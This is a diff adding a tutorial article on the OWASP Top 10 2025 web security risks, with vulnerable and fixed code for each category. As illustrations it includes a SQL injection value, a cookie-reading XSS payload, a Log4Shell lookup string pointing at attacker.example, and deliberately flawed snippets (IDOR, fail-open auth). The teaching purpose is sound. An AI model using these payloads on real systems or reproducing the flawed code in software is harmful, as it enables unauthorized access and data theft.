@@ -1,0 +1,307 @@
+export const metadata = {
+  title: 'OWASP Top 10',
+  date: '2026-12-19',
+  excerpt: 'The OWASP Top 10, the best-known list of web application security risks: who publishes it, how it\'s made, each of the ten 2025 categories with an example and a fix, what changed since 2021, and how to use it without mistaking it for a security standard.',
+  tags: ['Web', 'Security'],
+};
+
+# OWASP Top 10
+
+Most security holes in web applications aren't new. Permissions nobody checks on the server, queries built from user input, passwords stored with the wrong hash: the same mistakes show up year after year, in code written by people who never saw the last breach. The OWASP Top 10 exists so that every developer knows these mistakes by name.
+
+OWASP is a nonprofit foundation that publishes free material on application security, and the Top 10 is its best-known project: a list of the ten most critical security risks to web applications, rebuilt every few years, mostly from real testing data. It doesn't cover everything, and it isn't meant to. It shows where to look first.
+
+This article covers what OWASP is, how the list is made, each of the ten 2025 categories with an example and a fix, what changed since 2021, and how to use the list well. [Web Application Firewall (WAF)](/articles/web-application-firewall) covers a defense that stops some of these attacks before they reach the application.
+
+```mermaid
+mindmap
+    root((OWASP Top 10))
+        What OWASP Is
+        How the List Is Made
+        The Ten Risks
+            Access Control
+            Misconfiguration
+            Supply Chain
+            Cryptography
+            Injection
+            Insecure Design
+            Authentication
+            Integrity
+            Logging and Alerting
+            Exceptional Conditions
+        Changes Since 2021
+        Using the Top 10
+        Common Misconceptions
+```
+
+---
+
+## What OWASP Is
+
+OWASP started in 2001 as an online community and became a nonprofit foundation in 2004. The name stood for Open Web Application Security Project until 2023, when the W changed from Web to Worldwide, since its work had grown beyond the web. Everything it publishes is free and open source, written mostly by volunteers, and it runs local chapters and conferences around the world.
+
+The Top 10 is one project among many. A few others are worth knowing:
+
+| Project | What It's For |
+| :--- | :--- |
+| ASVS (Application Security Verification Standard) | A detailed list of security requirements, in three levels, for building and testing applications |
+| Cheat Sheet Series | Short, practical guides to specific topics, such as password storage or preventing SQL injection |
+| Juice Shop | A deliberately insecure web shop for practicing attacks safely |
+| Dependency-Check | A tool that scans a project's dependencies for known vulnerabilities |
+| CRS (Core Rule Set) | Open-source rules that web application firewalls use to detect attacks |
+| API Security Top 10 | The same idea as the Top 10, for APIs |
+
+---
+
+## How the List Is Made
+
+The Top 10 isn't a list of attacks. Each entry is a category of weaknesses, drawn from the Common Weakness Enumeration (CWE), a catalog of software flaws maintained by MITRE. SQL injection, for example, is CWE-89, and it sits in the Injection category with dozens of related weaknesses, such as cross-site scripting and OS command injection.
+
+For the 2025 edition, organizations that test applications for a living contributed data on more than 2.8 million applications. Categories were ranked mainly by incidence rate, the share of tested applications with at least one weakness in the category, with exploitability and impact scores from published vulnerabilities (CVEs) also counted. Eight categories came from that data. The other two were voted in through a survey of security practitioners, because some problems, such as attacks on the software supply chain, are hard to find with testing tools and so barely show up in the data.
+
+The first list came out in 2003, and the 2025 edition is the eighth. OWASP calls the Top 10 an awareness document: it names the most important risks, but it isn't a complete checklist. For a standard to build and test against, OWASP recommends ASVS.
+
+---
+
+## The Ten Risks
+
+Here is the 2025 list:
+
+| ID | Category | In Short |
+| :--- | :--- | :--- |
+| A01 | Broken Access Control | Users can act outside their permissions |
+| A02 | Security Misconfiguration | Unsafe settings, defaults, or leftovers |
+| A03 | Software Supply Chain Failures | Third-party code and tools that are vulnerable or compromised |
+| A04 | Cryptographic Failures | Missing, weak, or misused cryptography |
+| A05 | Injection | Untrusted input runs as code or a query |
+| A06 | Insecure Design | Flaws in the plan, not the code |
+| A07 | Authentication Failures | Attackers can log in as someone else |
+| A08 | Software or Data Integrity Failures | Code or data trusted without being checked |
+| A09 | Security Logging and Alerting Failures | Attacks go unnoticed |
+| A10 | Mishandling of Exceptional Conditions | Errors leave the system in an unsafe state |
+
+### A01: Broken Access Control
+
+Access control decides what each user is allowed to do. It breaks when the server doesn't check, so a user who changes an ID in a URL, calls an admin API directly, or edits a hidden form field gets something that isn't theirs. In 2025, this category also absorbed server-side request forgery (SSRF), where an attacker makes the server fetch a URL of the attacker's choosing, often one on the internal network.
+
+A classic example is an insecure direct object reference (IDOR):
+
+```javascript
+app.get('/api/orders/:id', requireLogin, async (req, res) => {
+  const order = await db.orders.findOne({ id: req.params.id });
+  res.json(order);
+});
+```
+
+Any logged-in user can read any order by counting through IDs: `/api/orders/1042`, `/api/orders/1043`, and so on. Logging in proves who the user is. It says nothing about which orders they may see. The fix is to check ownership on the server, on every request:
+
+```javascript
+app.get('/api/orders/:id', requireLogin, async (req, res) => {
+  const order = await db.orders.findOne({
+    id: req.params.id,
+    userId: req.user.id,
+  });
+  if (!order) return res.status(404).end();
+  res.json(order);
+});
+```
+
+With the owner in the query, someone else's order is never even loaded, and returning 404 rather than 403 doesn't confirm that it exists. Hiding a button in the UI isn't access control, because anyone can send the request without the button. Deny by default, and enforce every rule on the server.
+
+### A02: Security Misconfiguration
+
+The code can be fine and the deployment still wide open. Typical cases are a default admin password nobody changed, debug mode left on in production so error pages show stack traces, a storage bucket anyone on the internet can read, and missing security headers. XML parsers that resolve external entities (XXE) also fall here, because whether a parser does that is a setting.
+
+This category moved from fifth to second in 2025. As more of an application's behavior lives in configuration, from cloud permissions to container settings, there's more of it to get wrong. The fix is to make configuration repeatable and reviewed: build every environment from the same scripts, remove features and accounts you don't use, and check settings automatically instead of trusting someone to remember.
+
+### A03: Software Supply Chain Failures
+
+A modern application is mostly other people's code. A typical Node.js project pulls in hundreds of packages, most of them dependencies of dependencies, and each one runs with the same access as your own code. This category covers everything that can go wrong along that chain: a library with a known vulnerability, a package taken over by an attacker, a compromised build server.
+
+Two incidents show the first two. In December 2021, Log4Shell, a flaw in the Java logging library Log4j, let attackers run code on a server just by getting it to log a string like `${jndi:ldap://attacker.example/a}`. Log4j sat so deep in dependency trees that many teams spent weeks just finding where they used it. In September 2025, an attacker used a fake npm support email to steal a maintainer's login and published malicious versions of chalk, debug, and more than a dozen other packages, together downloaded billions of times a week. The added code tried to redirect cryptocurrency payments in the browsers of anyone using a site built with those versions.
+
+The fixes start with knowing what you ship. Commit a lockfile and install from it, track every dependency, including indirect ones, in a software bill of materials (SBOM), and let a tool such as Dependabot or OWASP Dependency-Check flag known vulnerabilities. Update deliberately rather than automatically, protect publishing and deployment accounts with phishing-resistant authentication such as security keys, and treat the CI/CD pipeline with the same care as production, because it can change production.
+
+### A04: Cryptographic Failures
+
+This category covers data that should be protected by cryptography but isn't, or is protected badly: traffic sent over plain HTTP, passwords stored with a fast hash, homemade encryption schemes, keys committed to a Git repository.
+
+Passwords are the classic case. For storing them, a fast hash like MD5 or SHA-256 is exactly wrong: a modern GPU can try billions of SHA-256 guesses per second, so a leaked table of SHA-256 password hashes falls quickly. Password hashing algorithms such as Argon2id are slow on purpose and add a random salt to each password. [Hashing](/articles/network-hashing) covers the difference.
+
+For everything else, use TLS for all traffic, including between internal services, rely on well-reviewed libraries instead of writing your own cryptography, and keep keys in a secrets manager rather than in source code.
+
+### A05: Injection
+
+Injection happens when user input reaches an interpreter, such as a SQL database, a shell, or the browser's HTML parser, and the interpreter treats part of it as code. It fell from third to fifth in 2025, but it still has more published vulnerabilities (CVEs) than any other category.
+
+Here's a query built from a URL parameter:
+
+```javascript
+const sql = `SELECT * FROM orders
+  WHERE user_id = ${req.user.id} AND status = '${req.query.status}'`;
+const orders = db.prepare(sql).all();
+```
+
+A status of `shipped` works as intended. A status of `x' OR '1'='1` turns the query into this:
+
+```sql
+SELECT * FROM orders
+  WHERE user_id = 7 AND status = 'x' OR '1'='1'
+```
+
+`AND` binds more tightly than `OR`, so the condition is true for every row, and user 7 gets everyone's orders. The fix is a parameterized query, which sends the SQL and the values separately, so a value can never become code:
+
+```javascript
+const sql = 'SELECT * FROM orders WHERE user_id = ? AND status = ?';
+const orders = db.prepare(sql).all(req.user.id, req.query.status);
+```
+
+Cross-site scripting (XSS) is the same mistake in a web page:
+
+```javascript
+results.innerHTML = `<p>No results for ${query}</p>`;
+```
+
+If an attacker gets someone to open a link that searches for `<img src=x onerror="alert(document.cookie)">`, the attacker's script runs in that person's browser, with access to everything the page can reach. Set text as text instead:
+
+```javascript
+const p = document.createElement('p');
+p.textContent = `No results for ${query}`;
+results.replaceChildren(p);
+```
+
+A few details:
+
+- A `<script>` tag inserted through `innerHTML` doesn't run, but event handlers like `onerror` do, which is why XSS payloads so often use an image tag
+- Frameworks such as React and Angular escape values by default, which prevents most XSS. The risk comes back with their escape hatches, like React's `dangerouslySetInnerHTML`
+- Placeholders work for values, not for table or column names. If those come from user input, check them against a fixed list
+- [DOM: Document Object Model](/articles/web-dom) covers `textContent` and `innerHTML` in more detail
+
+### A06: Insecure Design
+
+Some flaws are in the plan, not the code. Every line works as written, and the system is still unsafe.
+
+A ticketing site holds seats for ten minutes while a customer pays, and it doesn't limit how many holds one account can make. A bot holds every seat for a popular show, then holds them again when the ten minutes run out. Real customers see a sold-out show that never sells a ticket. No code review would catch this, because nothing is broken. The design never asked what an abuser would do, and a perfect implementation of a flawed design is still flawed.
+
+The fix belongs in the design phase. Threat modeling means asking how each feature could be abused before it's built, and the answers become requirements, like a cap on holds per account and per payment card. [Software Development Life Cycle (SDLC)](/articles/sdlc) covers where design fits in the process.
+
+### A07: Authentication Failures
+
+Authentication fails when an attacker can log in as someone else. A common attack is credential stuffing: trying usernames and passwords leaked from other sites, because many people reuse passwords. Bots can try millions of pairs, and even a small success rate adds up to thousands of accounts.
+
+Multi-factor authentication stops most of these attacks. Beyond that, check new passwords against lists of breached ones, slow down repeated failed logins without locking real users out, and return the same error whether the username or the password was wrong. Let the server manage sessions, and end them on logout and after a period of inactivity.
+
+### A08: Software or Data Integrity Failures
+
+This category is about trusting code or data without checking that it's what you expect: updates installed without verifying a signature, a CI/CD pipeline anyone with repository access can change, or serialized objects from a client turned back into live objects on the server, known as insecure deserialization. It overlaps with A03, and the difference is focus: A08 is about whether code and data are verified before they're trusted.
+
+A small, common example is a script loaded from a CDN. If the CDN is compromised, every site that loads the file runs the attacker's code. Subresource Integrity (SRI) prevents that. The page includes a hash of the file it expects, and the browser refuses to run a file that doesn't match:
+
+```html
+<script
+  src="https://cdn.example.com/lib/1.2.3/lib.min.js"
+  integrity="sha256-w4o8Qb+kNXYHgaqzoqNchE8zZNJh4rUVvOHkndSDxV8="
+  crossorigin="anonymous"
+></script>
+```
+
+The `crossorigin` attribute is required here. The browser can only check the hash of a file from another origin if it was fetched with [CORS](/articles/web-cors), and a file it can't check doesn't run.
+
+### A09: Security Logging and Alerting Failures
+
+An attack nobody notices can go on for as long as the attacker likes. Breaches often go undetected for months, and some are discovered by someone outside the company, such as a customer or a journalist. The 2025 name says Alerting where 2021 said Monitoring, and the difference matters: a log helps only if something reads it and alerts a person in time.
+
+Say an attacker tries 50,000 passwords against a login page over a weekend. If failed logins aren't logged, nobody will ever know. If they're logged but nothing alerts on the spike, someone might find out on Monday. Log failed logins, access control failures, and rejected input, with enough context to investigate: who, what, when, and from where. Alert on unusual patterns, and keep logs somewhere an attacker who breaks in can't erase them. Never log passwords, tokens, or full card numbers.
+
+### A10: Mishandling of Exceptional Conditions
+
+New in 2025, this category covers what happens when things go wrong: a database times out, a service returns garbage, an upload is cut off halfway. If the code doesn't handle these cases, the system can leak details through error messages or leave a transaction half done. Worst of all, it can fail open, allowing what it should deny:
+
+```javascript
+async function requireAdmin(req, res, next) {
+  try {
+    const user = await auth.verify(req.headers.authorization);
+    if (!user.isAdmin) return res.status(403).end();
+  } catch (err) {
+    logger.error(err);
+  }
+  next();
+}
+```
+
+With a valid token, this works. But when `auth.verify` throws, because the token is malformed or the auth service is down, the error is logged and the request goes through. An attacker only has to send a broken token. The fix is to fail closed, so the request continues only when the check has passed:
+
+```javascript
+async function requireAdmin(req, res, next) {
+  let user;
+  try {
+    user = await auth.verify(req.headers.authorization);
+  } catch (err) {
+    logger.error(err);
+    return res.status(401).end();
+  }
+  if (!user.isAdmin) return res.status(403).end();
+  next();
+}
+```
+
+The same idea applies everywhere. Catch errors where you can handle them, roll back transactions that fail partway, and show users a generic error while the details go to the logs.
+
+---
+
+## What Changed Since 2021
+
+The 2025 list adds two categories and merges one into another:
+
+| 2021 | 2025 |
+| :--- | :--- |
+| A01 Broken Access Control | A01 Broken Access Control |
+| A02 Cryptographic Failures | A04 Cryptographic Failures |
+| A03 Injection | A05 Injection |
+| A04 Insecure Design | A06 Insecure Design |
+| A05 Security Misconfiguration | A02 Security Misconfiguration |
+| A06 Vulnerable and Outdated Components | A03 Software Supply Chain Failures |
+| A07 Identification and Authentication Failures | A07 Authentication Failures |
+| A08 Software and Data Integrity Failures | A08 Software or Data Integrity Failures |
+| A09 Security Logging and Monitoring Failures | A09 Security Logging and Alerting Failures |
+| A10 Server-Side Request Forgery (SSRF) | Merged into A01 |
+| None | A10 Mishandling of Exceptional Conditions |
+
+A few details:
+
+- Vulnerable and Outdated Components grew into Software Supply Chain Failures. The old category covered libraries with known bugs. The new one also covers the build systems and registries that deliver them, and attackers who target those directly
+- SSRF was its own category in 2021, voted in by the survey. In 2025, it's part of Broken Access Control
+
+---
+
+## Using the Top 10
+
+The Top 10 works best as a shared vocabulary and a starting point:
+
+- Training. It's the right first list for a developer learning security, and most categories come down to habits, like parameterized queries and server-side permission checks
+- Code review. Asking "who is allowed to do this, and where is that checked?" for every new endpoint catches access control bugs that tools miss
+- Testing. Static analysis (SAST) finds patterns like SQL built from strings in source code, dynamic scanners (DAST) probe the running app, and software composition analysis (SCA) checks dependencies. None of them understands what the app is supposed to allow, so access control and design flaws still need a person
+- Defense in depth. A web application firewall can block many injection attempts before they reach the app. It can't tell that user 7 shouldn't see order 1043
+
+Where the list falls short is as a standard. "Top 10 compliant" says little about an application, and OWASP discourages claims of full coverage. For requirements you can build and test against, use ASVS, which lists hundreds of them across three levels.
+
+---
+
+## Common Misconceptions
+
+| Common Misconception | What's Actually True |
+| :--- | :--- |
+| The Top 10 is a security standard. | It's an awareness document. For a standard to build and test against, OWASP recommends ASVS. |
+| The Top 10 is a list of attacks. | Each entry is a category of weaknesses that groups many related CWEs. |
+| Covering the Top 10 makes an application secure. | It covers the most common risks, not all of them. OWASP discourages claims of full coverage. |
+| Injection fell to fifth, so it matters less now. | The ranking mostly reflects how often testers find a weakness, not how much damage it does. Injection still has more published vulnerabilities than any other category. |
+| A WAF takes care of the Top 10. | It can stop many injection attempts, but it can't see broken access control, insecure design, or a stolen password used to log in. |
+| Hiding admin links protects admin pages. | Anyone can send a request without the link. Every permission has to be checked on the server. |
+
+---
+
+## Conclusion
+
+The OWASP Top 10 is a short list of where web applications most often break: permissions not checked on the server, unsafe settings, dependencies nobody tracks, misused cryptography, input treated as code, designs that never considered abuse, logins that are easy to take over, code trusted without checks, attacks nobody sees, and errors that leave the door open.
+
+Most of the fixes are habits rather than products: check access on the server, use parameterized queries, hash passwords with a slow algorithm, know what's in your dependencies, and fail closed. Learn the list, and when you need the full checklist, use ASVS.
